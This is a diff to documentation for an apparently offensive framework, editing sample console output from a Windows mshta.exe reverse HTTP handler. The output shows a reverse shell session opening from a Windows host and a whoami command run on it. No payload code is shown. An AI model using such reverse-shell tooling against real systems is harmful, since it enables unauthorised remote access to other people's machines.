@@ -47,6 +47,17 @@ After this command is executed, we will get the session.
 [*] Sending payload stage (1729 bytes)...
 [*] Establishing connection (192.168.1.95:49276 -> 0.0.0.0:8888)...
 [+] Shell session 0 opened at 2021-12-24 01:38:23 MSK!
+[*] Interacting with session 0...
+[i] Type quit to stop interaction.
+
+Microsoft Windows [Version 6.1.7601]
+(c) Microsoft Corporation (Microsoft Corp.), 2009. All rights reserved.
+
+C:\Users\FELIX>whoami
+whoami
+felix-pb\felix
+
+C:\Users\FELIX> quit
 [+] Exploit module completed!
 (hsf: exploit: Windows mshta.exe Reverse HTTP Handler)>
 ```
@@ -60,18 +71,11 @@ Opened Sessions:
  
     ID    Platform    Architecture    Type     Host            Port
     --    --------    ------------    ----     ----            ----
-    0     windows     generic         shell    192.168.1.65    8888
+    0     windows     generic         shell    192.168.1.95    8888
  
 (hsf: exploit: Windows mshta.exe Reverse HTTP Handler)> sessions -i 0
 [*] Interacting with session 0...
 [i] Type quit to stop interaction.
-
-Microsoft Windows [Version 6.1.7601]
-(c) Microsoft Corporation (Microsoft Corp.), 2009. All rights reserved.
-
-C:\Users\FELIX>whoami
-whoami
-felix-pb\felix
 
 C:\Users\FELIX>
 ```
